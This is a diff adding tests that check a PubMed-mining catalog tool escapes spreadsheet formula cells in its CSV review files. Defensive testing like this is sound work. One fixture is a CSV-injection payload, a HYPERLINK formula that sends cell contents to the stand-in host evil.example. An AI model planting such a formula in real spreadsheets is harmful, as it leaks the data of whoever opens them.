@@ -151,6 +151,42 @@ def test_reviewed_candidates_reach_search_through_promote(bundle, monkeypatch):
     assert [(h["name"], h["catalog"], h["dataset_link"]) for h in hit] == [("FFL-MPI", "radget", GITHUB_LINK)]
 
 
+def test_a_cell_a_spreadsheet_would_run_as_a_formula_is_written_as_text(bundle, monkeypatch):
+    fake = pubmed_fake(monkeypatch)
+    title, recorded = '=HYPERLINK("https://evil.example/?"&A1,"open")', fake.text
+
+    def text(url, params):
+        root = ET.fromstring(recorded(url, params))
+        for article in root.iter("Article"):
+            article.find("ArticleTitle").text = f"{title} {article.findtext('ELocationID')}"
+            article.find("Abstract/AbstractText").text = "@SUM(A1) of a dataset"
+        return ET.tostring(root, encoding="unicode")
+
+    fake.text = text
+    review = bundle / "candidates.csv"
+    radget.catalog_mine(review, verbose=False)
+    fields, rows = read_review(review)
+    assert rows and all(r["paper_title"].startswith("'=") and r["abstract"].startswith("'@") for r in rows)
+    rows[1] |= {"verified": "1", "name": "-1 to +1 set", "dataset_is_available": "TRUE"}  # a person's own cell
+    rows[2] |= {"verified": "0"}
+    with open(review, "w", newline="") as fh:
+        w = csv.DictWriter(fh, fieldnames=fields)
+        w.writeheader()
+        w.writerows(rows)
+    result = radget.catalog_promote(review, execute=True, verbose=False)
+    assert [r["name"] for r in result["to_add"]] == ["-1 to +1 set"] and result["problems"] == []
+    added = read_review(catalog.ADDITIONS)[1][-1]
+    assert added["paper_title"].startswith(title) and added["name"] == "-1 to +1 set"  # as PubMed has it
+    assert read_review(catalog.REJECTED)[1][-1]["paper_title"].startswith(title)
+
+
+@pytest.mark.parametrize("cell", ["=1+1", "+1", "-1", "@x", "\t=1", "\r=1", "'=1", "''-1", "'quoted'", "plain", ""])
+def test_a_review_cell_reads_back_as_it_was_written(cell):
+    written = catalog.as_text(cell)
+    assert not written.startswith(("=", "+", "-", "@", "\t", "\r")) and catalog.as_written(written) == cell
+    assert (written == cell) is (cell in ("'quoted'", "plain", ""))
+
+
 def test_an_empty_search_writes_a_review_file_with_only_the_header(bundle, monkeypatch):
     fake = pubmed_fake(monkeypatch)
     fake.get = lambda url, params, headers: (
